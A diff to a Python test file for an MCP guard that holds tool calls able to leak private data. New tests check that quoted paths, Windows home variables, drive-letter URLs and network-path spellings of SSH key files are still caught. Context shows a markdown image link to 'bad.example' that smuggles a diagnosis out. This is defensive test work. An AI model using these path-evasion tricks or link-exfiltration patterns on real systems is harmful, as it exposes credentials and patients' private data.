@@ -25,7 +25,7 @@ from cim.dashboard import words
 from cim.mcp.guard import REASONS, Blocked, Guard, entry_digest
 from cim.mcp.http_gateway import GatewayRoute
 from cim.mcp.proxy import Mode, ProxyConfig, run_proxy
-from cim.mcp.sending import SendRules
+from cim.mcp.sending import SendRules, _as_paths
 
 KEY = "zq7RkT2mWv9LpX4sBn8YcJ6dHf3GaE5u"  # made up, gitleaks:allow
 RECORD = "Ali Raza, bed 4, asthma"
@@ -322,6 +322,18 @@ def test_a_command_that_names_a_private_file_is_held(tmp_path: Path) -> None:
     assert _reason(rules, "run", {"command": "zip a.zip '/data/patients/ali.txt'"}) is not None
 
 
+@pytest.mark.parametrize("quote", ["'", '"'])
+def test_a_quoted_private_path_with_spaces_is_held(tmp_path: Path, quote: str) -> None:
+    command = f"type {quote}/data/patients/ali khan/notes.txt{quote}"
+    rules = _rules(tmp_path, RULES.replace("*/patients/*", "/data/patients/ali khan/*"))
+    assert _reason(rules, "run", {"command": command}) == "send_after_private_read"
+
+
+def test_a_drive_letter_does_not_hide_a_private_path() -> None:
+    paths = list(_as_paths("file:///C:/../data/patients/ali.txt"))
+    assert paths == ["/C:/../data/patients/ali.txt", "C:/../data/patients/ali.txt"]
+
+
 def test_a_link_in_a_text_counts_only_after_a_private_read(tmp_path: Path) -> None:
     rules = _rules(tmp_path)
     mail = {"to": "dr@hospital.example", "body": "![](https://bad.example/?q=asthma)"}
@@ -338,6 +350,9 @@ def test_a_link_in_a_text_counts_only_after_a_private_read(tmp_path: Path) -> No
     [
         "~/.ssh/id_rsa",
         "$HOME/.ssh/id_rsa",
+        "%UserProfile%/.ssh/config",
+        "%HOMEDRIVE%%HOMEPATH%/.ssh/config",
+        "$env:USERPROFILE/.ssh/config",
         "file://{home}/.ssh/id_rsa",
         ".env",
     ],
@@ -350,7 +365,8 @@ def test_naming_a_private_file_marks_the_session(tmp_path: Path, path: str) -> N
 
 
 def test_a_private_file_written_as_a_network_path_is_held(tmp_path: Path) -> None:
-    path = f"/{Path.home()}/.ssh/id_rsa"  # "//home/me" is also a local path on Linux
+    home = str(Path.home()).lstrip("/")
+    path = f"//{home}/.ssh/id_rsa"  # "//home/me" is also a local path on Linux
     assert _reason(_rules(tmp_path), "read_file", {"path": path}) == "send_after_private_read"
 
 
